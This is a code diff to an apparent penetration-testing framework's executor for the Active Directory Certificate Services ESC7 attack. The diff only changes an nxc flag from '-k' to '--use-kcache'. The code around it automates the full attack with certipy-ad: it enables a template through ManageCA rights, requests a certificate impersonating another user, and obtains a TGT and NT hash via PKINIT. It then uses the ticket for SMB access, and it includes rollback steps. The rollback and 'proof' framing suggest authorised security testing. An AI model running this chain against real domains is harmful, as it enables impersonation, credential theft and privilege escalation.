@@ -51,7 +51,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
                             "CA via ManageCA, then request a cert on.")
     recipe_ref = ("UNVERIFIED ADCS-ESC7 ManageCA direct-issue path: certipy-ad ca "
                   "-list-templates (baseline) ; -enable-template <T> ; certipy-ad req "
-                  "-template <T> -upn <impersonate> -> auth (PKINIT) -> nxc smb -k ; "
+                  "-template <T> -upn <impersonate> -> auth (PKINIT) -> nxc smb --use-kcache ; "
                   "ROLLBACK -disable-template <T> + independent -list-templates "
                   "read-back + destroy issued key material")
 
@@ -67,7 +67,7 @@ class ADCSESC7Executor(ADCSRequestExecutor):
             f"-template {v['template']} -upn {v['impersonate']}@{ctx.config.domain} "
             f"-target {v['ca_host']}{scheme}   (issue cert -> pfx + serial)",
             f"certipy-ad auth -pfx *** -dc-ip {dc}   (PKINIT -> TGT + NT hash)",
-            f"nxc smb {v['target_host']} -k   (ticket-backed access = proof)",
+            f"nxc smb {v['target_host']} --use-kcache   (ticket-backed access = proof)",
             "ROLLBACK: certipy-ad ca -disable-template + independent -list-templates "
             "read-back (template absent) + destroy issued "
             "key material",
@@ -177,7 +177,8 @@ class ADCSESC7Executor(ADCSRequestExecutor):
         # 4) ticket-backed access = the terminal proof --------------------------------
         nxc_ok = False
         if auth_ok:
-            nxc_argv = ["nxc", "smb", target_host, "-k", *netresolve.nxc_kerberos_flags(cfg)]
+            nxc_argv = ["nxc", "smb", target_host, "--use-kcache",
+                        *netresolve.nxc_kerberos_flags(cfg)]
             res = ctx.runner.run(nxc_argv, timeout=cfg.tool_timeout_s,
                                  env={"KRB5CCNAME": ccache} if ccache else None,
                                  cwd=str(out_dir))
